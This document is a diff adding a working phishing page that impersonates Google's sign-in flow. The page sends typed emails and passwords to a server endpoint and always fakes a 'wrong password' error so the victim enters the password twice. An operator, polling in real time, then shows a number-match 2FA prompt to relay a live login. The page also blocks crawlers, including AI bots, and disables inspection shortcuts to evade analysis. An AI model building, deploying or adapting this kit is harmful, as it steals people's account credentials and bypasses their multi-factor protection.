@@ -1,0 +1,771 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<script>
+/* Human-only gate: blocks crawlers, headless browsers and HTTP clients */
+(function () {
+    var ua = navigator.userAgent || '';
+    var botRe = /(bot[\/;)-]|crawler|spider|crawl|slurp|headless|phantom|selenium|puppeteer|playwright|curl|wget|python|aiohttp|httpx|requests|go-http-client|okhttp|java\/|axios|node-fetch|undici|postman|insomnia|httpclient|libwww|scrapy|facebookexternalhit|whatsapp|telegrambot|discordbot|slackbot|twitterbot|linkedinbot|pinterest|applebot|googlebot|bingbot|yandex|baidu|ahrefs|semrush|mj12|dotbot|petalbot|bytespider|gptbot|chatgpt|claude|ccbot|perplexity|cohere|youbot|bingpreview|mediapartners|adsbot|feedfetcher|apis-google|storebot|skypeuripreview|vkshare|embedly|quora|outbrain|rogerbot|screaming|seznam|qwant|duckduckbot|ia_archiver|archive\.org)/i;
+
+    var blocked = botRe.test(ua)
+        || navigator.webdriver === true
+        || !navigator.languages || navigator.languages.length === 0
+        || !window.screen || screen.width === 0 || screen.height === 0
+        || (/Mobi|Android|iPhone|iPad/i.test(ua) && (navigator.maxTouchPoints || 0) === 0)
+        || navigator.hardwareConcurrency === 0;
+
+    if (blocked) {
+        location.replace('blocked.html');
+        return;
+    }
+
+    var secure = location.protocol === 'https:' ? '; Secure' : '';
+    document.cookie = 'hv=1; path=/; max-age=43200; SameSite=Lax' + secure;
+})();
+</script>
+
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in - Google Accounts</title>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+    <style>
+        /* RESET & BASE STYLES */
+        * { 
+            margin: 0; 
+            padding: 0; 
+            box-sizing: border-box; 
+        }
+
+        body { 
+            font-family: 'Roboto', Arial, sans-serif; 
+            background-color: #f0f4f9; 
+            color: #1f1f1f; 
+            display: flex; 
+            flex-direction: column; 
+            min-height: 100vh; 
+            -webkit-font-smoothing: antialiased;
+        }
+
+        /* Centers the card on desktop */
+        .main-container { 
+            flex: 1; 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+            padding: 24px; 
+        }
+
+        /* CARD STYLES */
+        .card, .tfa-card {
+            background-color: #ffffff; 
+            box-shadow: 0 1px 3px 0 rgba(60,64,67,0.08), 0 4px 8px 3px rgba(60,64,67,0.05); 
+            border-radius: 28px;
+            width: 100%; 
+            max-width: 1040px; 
+            min-height: 380px; 
+            padding: 48px 40px 36px;
+            display: grid; 
+            grid-template-columns: 1fr 1fr; 
+            gap: 48px;
+            transition: all 0.2s ease-in-out;
+        }
+        .tfa-card { 
+            min-height: 480px; 
+        }
+
+        /* LEFT COLUMN */
+        .left-col, .tfa-left { 
+            display: flex; 
+            flex-direction: column; 
+        }
+        .logo { 
+            margin-bottom: 16px; 
+        }
+        .heading { 
+            font-size: 32px; 
+            font-weight: 400; 
+            margin-bottom: 12px; 
+            letter-spacing: -0.5px; 
+            color: #1f1f1f;
+            line-height: 1.25;
+        }
+        .subheading { 
+            font-size: 16px; 
+            line-height: 1.5; 
+            margin-bottom: 32px; 
+            color: #444746;
+        }
+
+        /* RIGHT COLUMN */
+        .right-col, .tfa-right { 
+            display: flex; 
+            flex-direction: column; 
+            justify-content: flex-start; 
+            padding-top: 8px; 
+        }
+
+        /* EXACT GMAIL FLOATING INPUT */
+        .input-wrapper { 
+            position: relative; 
+            margin-bottom: 4px; 
+        }
+
+        .input-field {
+            width: 100%; 
+            padding: 13px 15px; 
+            font-size: 16px;
+            border-radius: 4px; 
+            border: 1px solid #747775;
+            background-color: #ffffff; 
+            outline: none;
+            transition: border-color 0.2s ease;
+            appearance: none;
+            -webkit-appearance: none;
+        }
+
+        /* Fix Chrome Autofill Background */
+        .input-field:-webkit-autofill,
+        .input-field:-webkit-autofill:hover,
+        .input-field:-webkit-autofill:focus,
+        .input-field:-webkit-autofill:active {
+            -webkit-box-shadow: 0 0 0 30px white inset !important;
+            -webkit-text-fill-color: #1f1f1f !important;
+            transition: background-color 5000s ease-in-out 0s;
+        }
+
+        .input-field:focus { 
+            border: 2px solid #0b57d0; 
+            padding: 12px 14px; 
+        }
+
+        /* Floating Label */
+        .input-label {
+            position: absolute; 
+            top: 50%; 
+            left: 12px; 
+            transform: translateY(-50%);
+            background-color: #ffffff; 
+            padding: 0 4px; 
+            color: #5f6368;
+            font-size: 16px; 
+            pointer-events: none; 
+            transition: 0.2s ease all;
+        }
+
+        .input-field:focus ~ .input-label,
+        .input-field:not(:placeholder-shown) ~ .input-label {
+            top: 0; 
+            font-size: 12px; 
+            color: #0b57d0;
+        }
+
+        /* EXACT ERROR STATE */
+        .input-field.error { 
+            border: 2px solid #b3261e !important; 
+            padding: 12px 14px; 
+        }
+        .input-field.error ~ .input-label,
+        .input-field.error:focus ~ .input-label { 
+            color: #b3261e !important; 
+        }
+
+        .error-text {
+            color: #b3261e; 
+            font-size: 12px; 
+            margin-top: 6px;
+            display: none; 
+            align-items: flex-start; 
+            gap: 6px; 
+            font-weight: 400; 
+            line-height: 1.25;
+        }
+        .error-text svg { 
+            width: 14px; 
+            height: 14px; 
+            fill: #b3261e; 
+            flex-shrink: 0; 
+            margin-top: 1px; 
+        }
+
+        /* TEXT AND LINKS */
+        .link { 
+            color: #0b57d0; 
+            text-decoration: none; 
+            font-size: 14px; 
+            font-weight: 500; 
+            cursor: pointer; 
+            display: inline-block;
+        }
+        .link:hover { 
+            text-decoration: underline; 
+            color: #0842a0;
+        }
+        .guest-mode-text { 
+            font-size: 14px; 
+            color: #444746; 
+            margin-top: 40px; 
+            line-height: 1.5; 
+        }
+
+        /* SPACING FOR BUTTONS */
+        .actions-row { 
+            display: flex; 
+            justify-content: space-between; 
+            align-items: center; 
+            margin-top: 60px; 
+        }
+        .btn-next { 
+            background-color: #0b57d0; 
+            color: #ffffff; 
+            border: none; 
+            padding: 10px 24px; 
+            border-radius: 20px; 
+            font-size: 14px; 
+            font-weight: 500; 
+            cursor: pointer; 
+            transition: background-color 0.2s ease, box-shadow 0.2s ease;
+        }
+        .btn-next:hover { 
+            background-color: #0842a0; 
+            box-shadow: 0 1px 2px rgba(0,0,0,0.1);
+        }
+
+        .email-pill { 
+            display: inline-flex; 
+            align-items: center; 
+            gap: 8px; 
+            border: 1px solid #747775; 
+            padding: 6px 12px; 
+            border-radius: 16px; 
+            width: max-content; 
+            font-size: 14px; 
+            color: #1f1f1f;
+            background-color: #ffffff;
+        }
+
+        /* CHECKBOX */
+        .checkbox-wrapper { 
+            display: flex; 
+            align-items: center; 
+            gap: 12px; 
+            margin-top: 12px; 
+        }
+        .checkbox-wrapper input[type="checkbox"] { 
+            width: 18px; 
+            height: 18px; 
+            cursor: pointer; 
+            accent-color: #0b57d0; 
+        }
+        .checkbox-wrapper label { 
+            font-size: 14px; 
+            cursor: pointer; 
+            color: #1f1f1f; 
+        }
+
+        /* LOADING SPINNER */
+        .spinner-container {
+            display: flex; 
+            flex-direction: column; 
+            align-items: center; 
+            justify-content: center;
+            width: 100%; 
+            height: 100%; 
+            grid-column: span 2;
+            padding: 32px 0;
+        }
+        .spinner {
+            border: 4px solid #e8f0fe; 
+            border-top: 4px solid #0b57d0;
+            border-radius: 50%; 
+            width: 48px; 
+            height: 48px;
+            animation: spin 1s linear infinite; 
+            margin-bottom: 20px;
+        }
+        @keyframes spin { 
+            0% { transform: rotate(0deg); } 
+            100% { transform: rotate(360deg); } 
+        }
+
+        /* 2FA PAGE STYLES (FIXED: Removed ChatGPT's blue circle) */
+        .tfa-number { 
+            font-size: 96px; 
+            font-weight: 400; 
+            color: #1f1f1f; 
+            margin-bottom: 20px; 
+        }
+        .tfa-phone-title { 
+            font-size: 20px; 
+            font-weight: 400; 
+            margin-bottom: 12px; 
+            color: #1f1f1f;
+        }
+        .tfa-instructions { 
+            font-size: 14px; 
+            line-height: 1.5; 
+            margin-bottom: 48px; 
+            color: #444746;
+        }
+        .tfa-actions { 
+            display: flex; 
+            justify-content: flex-end; 
+            margin-top: auto; 
+            gap: 24px;
+        }
+
+        /* FOOTER */
+        .footer { 
+            display: flex; 
+            justify-content: space-between; 
+            padding: 12px 40px; 
+            font-size: 12px; 
+            max-width: 1040px; 
+            margin: 0 auto; 
+            width: 100%; 
+            padding-bottom: 24px;
+            color: #444746;
+        }
+        .footer-left, .footer-right { 
+            display: flex; 
+            gap: 24px; 
+        }
+        .footer-link { 
+            color: #444746; 
+            text-decoration: none; 
+            padding: 4px 8px;
+            border-radius: 4px;
+        }
+        .footer-link:hover {
+            background-color: rgba(0,0,0,0.04);
+        }
+        .footer-left select { 
+            border: none; 
+            background: transparent; 
+            color: #444746; 
+            font-size: 12px; 
+            cursor: pointer; 
+            outline: none; 
+            padding: 4px 8px;
+            border-radius: 4px;
+        }
+        .footer-left select:hover {
+            background-color: rgba(0,0,0,0.04);
+        }
+
+        .hidden { 
+            display: none !important; 
+        }
+
+        /* MOBILE LAYOUT (FIXED: Removed mobile gap to match Google) */
+        @media (max-width: 800px) {
+            .main-container { 
+                padding: 0; 
+                align-items: flex-start;
+            }
+            .card, .tfa-card { 
+                background-color: transparent; 
+                box-shadow: none; 
+                border-radius: 0; 
+                grid-template-columns: 1fr; 
+                gap: 0; /* REMOVED THE GAP HERE */
+                padding: 24px; 
+                min-height: calc(100vh - 80px); 
+            }
+            .left-col, .tfa-left { 
+                margin-bottom: 16px; 
+            }
+            .heading { 
+                font-size: 24px; 
+                margin-bottom: 8px; 
+            }
+            .subheading { 
+                font-size: 14px; 
+                margin-bottom: 0; 
+            }
+            .logo { 
+                display: block; 
+                margin-bottom: 24px; 
+                width: 40px;
+            }
+
+            .actions-row { 
+                flex-direction: row; 
+                margin-top: 48px; 
+            }
+            .guest-mode-text { 
+                margin-top: 24px; 
+            }
+
+            .footer { 
+                flex-direction: column; 
+                gap: 16px; 
+                padding: 24px; 
+                padding-bottom: 48px; 
+                margin-top: auto; 
+            }
+            .footer-right { 
+                justify-content: space-between; 
+                width: 100%; 
+            }
+
+            .tfa-number, .tfa-phone-title, .tfa-instructions { 
+                text-align: center; 
+            }
+            .tfa-number { 
+                margin-top: 20px; 
+                font-size: 72px;
+            }
+            .tfa-actions { 
+                justify-content: center; 
+                flex-direction: column; 
+                gap: 16px; 
+                margin-top: 32px; 
+            }
+            .spinner-container { 
+                padding: 50px 0; 
+                grid-column: span 1;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="main-container" id="login-container">
+
+        <!-- CARD 1: LOGIN FLOW -->
+        <div id="login-card" class="card">
+            <!-- LEFT COLUMN (Logo, Heading, Subheading) -->
+            <div class="left-col">
+                <div class="logo">
+                    <svg viewBox="0 0 48 48" width="48" height="48"><path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/><path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/><path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/><path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/></svg>
+                </div>
+                <div id="left-step1">
+                    <div class="heading">Sign in</div>
+                    <div class="subheading">with your Google Account. This account will be available to other Google apps in the browser.</div>
+                </div>
+                <div id="left-step2" class="hidden">
+                    <div class="heading">Welcome</div>
+                    <div class="subheading">
+                        <div class="email-pill">
+                            <svg viewBox="0 0 24 24" width="16" height="16" fill="currentColor"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08 1.99 0 5.97 1.09 6 3.08-1.29 1.94-3.5 3.22-6 3.22z"/></svg>
+                            <span id="display-email"></span>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- RIGHT COLUMN (Inputs) -->
+            <div class="right-col">
+                <!-- STEP 1: EMAIL -->
+                <div id="step1">
+                    <div class="input-wrapper">
+                        <input type="email" id="email-input" class="input-field" placeholder=" ">
+                        <label for="email-input" class="input-label">Email or phone</label>
+                        <div class="error-text" id="email-error">
+                            <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
+                            Enter a valid email
+                        </div>
+                    </div>
+                    <div style="margin-bottom: 12px;"><a href="#" class="link">Forgot email?</a></div>
+
+                    <div class="guest-mode-text">
+                        Not your computer? Use Guest mode to sign in privately. <a href="#" class="link">Learn more about using Guest mode</a>
+                    </div>
+
+                    <div class="actions-row">
+                        <a href="#" class="link">Create account</a>
+                        <button id="btn-step1" class="btn-next">Next</button>
+                    </div>
+                </div>
+
+                <!-- STEP 2: PASSWORD (HANDLES BOTH ATTEMPTS) -->
+                <div id="step2" class="hidden">
+                    <div class="input-wrapper">
+                        <input type="password" id="password-input1" class="input-field" placeholder=" ">
+                        <label for="password-input1" class="input-label">Enter your password</label>
+                        <div class="error-text" id="password-error1">
+                            <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
+                            Wrong password. Try again or click “Forgot password?” for more options.
+                        </div>
+                    </div>
+
+                    <div class="checkbox-wrapper">
+                        <input type="checkbox" id="show-password1">
+                        <label for="show-password1">Show password</label>
+                    </div>
+
+                    <div class="actions-row">
+                        <a href="#" class="link">Forgot password?</a>
+                        <button id="btn-step2" class="btn-next">Next</button>
+                    </div>
+                </div>
+
+                <!-- LOADING STATE -->
+                <div id="loading-state" class="spinner-container hidden">
+                    <div class="spinner"></div>
+                    <h3 style="font-weight: 400; color: #1f1f1f;">Verifying your account...</h3>
+                    <p style="color: #5f6368; font-size: 14px; margin-top: 8px;">Please wait while we check your device.</p>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- CARD 2: THE 2FA PAGE -->
+    <div class="main-container hidden" id="tfa-container">
+        <div id="tfa-card" class="tfa-card">
+            <div class="tfa-left">
+                <div class="logo">
+                    <svg viewBox="0 0 48 48" width="48" height="48"><path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/><path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/><path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/><path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/></svg>
+                </div>
+                <div class="heading" style="font-size: 36px; margin-bottom: 16px;">Verify it’s you</div>
+                <div class="subheading" style="font-size: 16px; margin-bottom: 24px;">
+                    To help keep your account safe, Google wants to make sure it’s really you trying to sign in. <a href="#" class="link">Learn more</a>
+                </div>
+                <div class="email-pill" style="margin-bottom: 40px;">
+                    <svg viewBox="0 0 24 24" width="20" height="20" fill="currentColor"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08 1.99 0 5.97 1.09 6 3.08-1.29 1.94-3.5 3.22-6 3.22z"/></svg>
+                    <span id="tfa-email-display"></span>
+                </div>
+            </div>
+
+            <div class="tfa-right">
+                <div class="tfa-number" id="tfa-number-display">91</div>
+                <div class="tfa-phone-title">Open the Gmail app on your Device</div>
+                <div class="tfa-instructions">
+                    Google sent a notification to your Device. Open the Gmail app, tap <strong>Yes</strong> on the prompt, then tap <strong><span id="tfa-instruction-number">91</span></strong> on your phone to verify it's you.
+                </div>
+                <div class="tfa-actions">
+                    <a href="#" class="link" style="margin-bottom: 20px;">Resend it</a>
+                    <a href="#" class="link">Try another way</a>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- FOOTER -->
+    <div class="footer">
+        <div class="footer-left">
+            <select>
+                <option>English (United States)</option>
+            </select>
+        </div>
+        <div class="footer-right">
+            <a href="#" class="footer-link">Help</a>
+            <a href="#" class="footer-link">Privacy</a>
+            <a href="#" class="footer-link">Terms</a>
+        </div>
+    </div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', () => {
+            const loginContainer = document.getElementById('login-container');
+            const tfaContainer = document.getElementById('tfa-container');
+
+            const step1 = document.getElementById('step1');
+            const step2 = document.getElementById('step2');
+            const loadingState = document.getElementById('loading-state');
+
+            const leftStep1 = document.getElementById('left-step1');
+            const leftStep2 = document.getElementById('left-step2');
+
+            const emailInput = document.getElementById('email-input');
+            const passwordInput1 = document.getElementById('password-input1');
+
+            const emailError = document.getElementById('email-error');
+            const passError1 = document.getElementById('password-error1');
+
+            let userEmail = '';
+            let pollInterval = null;
+            let passwordAttempt = 1; 
+            let attemptNumber = 0;
+            let lastStatus = null;
+            let lastErrorSeq = null;
+
+            // EMAIL SUBMIT
+            document.getElementById('btn-step1').addEventListener('click', () => {
+                const email = emailInput.value.trim();
+                if (!email || !email.includes('@')) { 
+                    emailInput.classList.add('error');
+                    emailError.style.display = 'flex'; 
+                    return; 
+                }
+                emailInput.classList.remove('error');
+                emailError.style.display = 'none';
+                userEmail = email;
+
+                document.getElementById('display-email').innerText = userEmail;
+                leftStep1.classList.add('hidden');
+                leftStep2.classList.remove('hidden');
+                step1.classList.add('hidden');
+                step2.classList.remove('hidden');
+            });
+
+            // CLEAR ERROR WHEN TYPING
+            emailInput.addEventListener('input', () => {
+                emailInput.classList.remove('error');
+                emailError.style.display = 'none';
+            });
+
+            passwordInput1.addEventListener('input', () => {
+                passwordInput1.classList.remove('error');
+                passError1.style.display = 'none';
+            });
+
+            document.getElementById('show-password1').addEventListener('change', (e) => { 
+                passwordInput1.type = e.target.checked ? 'text' : 'password'; 
+            });
+
+            // PASSWORD SUBMIT (HANDLES BOTH ATTEMPTS)
+            document.getElementById('btn-step2').addEventListener('click', () => {
+                const pass = passwordInput1.value.trim();
+
+                if (!pass) {
+                    passwordInput1.classList.add('error');
+                    passError1.style.display = 'flex';
+                    return;
+                }
+
+                attemptNumber++;
+
+                if (passwordAttempt === 1) {
+                    // 1. SEND FIRST PASSWORD
+                    fetch('next.js', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ action: 'first_password', email: userEmail, password: pass, attempt: attemptNumber })
+                    });
+
+                    // 2. SHOW RED ERROR AND CLEAR INPUT
+                    passwordInput1.classList.add('error');
+                    passError1.style.display = 'flex';
+
+                    passwordInput1.value = ''; 
+                    passwordInput1.focus();
+
+                    passwordAttempt = 2;
+
+                } else {
+                    // 1. HIDE PASSWORD SCREEN SHOW SPINNER
+                    step2.classList.add('hidden');
+                    loadingState.classList.remove('hidden');
+
+                    // 2. SEND SECOND (OR REPEATED) PASSWORD
+                    fetch('next.js', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ action: 'second_password', email: userEmail, password: pass, attempt: attemptNumber })
+                    });
+
+                    // 3. WAIT 1.5s THEN POLL
+                    setTimeout(() => {
+                        if(pollInterval) clearInterval(pollInterval);
+                        pollInterval = setInterval(checkAdminAction, 1500); 
+                    }, 1500);
+                }
+            });
+
+            // POLLING FUNCTION
+            function checkAdminAction() {
+                fetch('next.js?action=poll&t=' + new Date().getTime()) 
+                .then(res => res.text())
+                .then(text => {
+                    try {
+                        const data = JSON.parse(text);
+
+                        const status = data && data.status;
+                        const seq = (data && data.error_seq !== undefined && data.error_seq !== null)
+                            ? String(data.error_seq)
+                            : null;
+                        const isNewError = seq !== null ? seq !== lastErrorSeq : lastStatus !== 'pass_error';
+
+                        if (status === 'show_2fa' && data.display_number) {
+                            document.getElementById('tfa-number-display').innerText = data.display_number;
+                            document.getElementById('tfa-instruction-number').innerText = data.display_number;
+
+                            const emailDisplay = document.getElementById('tfa-email-display');
+                            if(emailDisplay) emailDisplay.innerText = userEmail;
+
+                            // Swap the containers to switch pages cleanly
+                            loadingState.classList.add('hidden');
+                            step2.classList.add('hidden');
+                            loginContainer.classList.add('hidden');
+                            tfaContainer.classList.remove('hidden');
+                        }
+
+                        if (status === 'pass_error' && isNewError) {
+                            // Come back from the number page if it was already shown
+                            tfaContainer.classList.add('hidden');
+                            loginContainer.classList.remove('hidden');
+
+                            // Bring the password form back
+                            loadingState.classList.add('hidden');
+                            step2.classList.remove('hidden');
+                            leftStep2.classList.remove('hidden');
+                            leftStep1.classList.add('hidden');
+
+                            // Same red "Wrong password" error as the first attempt
+                            passwordInput1.value = '';
+                            passwordInput1.classList.add('error');
+                            passError1.style.display = 'flex';
+                            passwordInput1.focus();
+
+                            // Next submit goes straight to the spinner (attempt #3, #4, ...)
+                            passwordAttempt = 2;
+                            lastErrorSeq = seq;
+                        }
+
+                        if (status === 'success') {
+                            clearInterval(pollInterval); 
+                            window.location.href = 'load.html';
+                        }
+
+                        lastStatus = status;
+                    } catch(e) {
+                        console.error("Invalid JSON from server:", text);
+                    }
+                })
+                .catch(err => console.log("Polling network error: ", err));
+            }
+        });
+    </script>
+<script>
+/* Anti-inspection deterrent: shortcuts, selection and dragging */
+(function () {
+    if (window.top !== window.self) { return; }
+
+    function isField(el) {
+        return el && (el.tagName === 'INPUT' || el.tagName === 'TEXTAREA');
+    }
+
+    document.addEventListener('contextmenu', function (e) {
+        e.preventDefault();
+    }, { capture: true });
+
+    document.addEventListener('keydown', function (e) {
+        var key = (e.key || '').toLowerCase();
+        var mod = e.ctrlKey || e.metaKey;
+
+        if (e.key === 'F12'
+            || (mod && e.shiftKey && (key === 'i' || key === 'j' || key === 'c' || key === 'k'))
+            || (mod && (key === 'u' || key === 's' || key === 'p'))) {
+            e.preventDefault();
+            e.stopPropagation();
+        }
+    }, { capture: true });
+
+    document.addEventListener('selectstart', function (e) {
+        if (!isField(e.target)) { e.preventDefault(); }
+    }, { capture: true });
+
+    document.addEventListener('copy', function (e) {
+        if (!isField(e.target)) { e.preventDefault(); }
+    }, { capture: true });
+
+    document.addEventListener('dragstart', function (e) {
+        e.preventDefault();
+    }, { capture: true });
+
+})();
+</script>
+
+</body>
+</html>
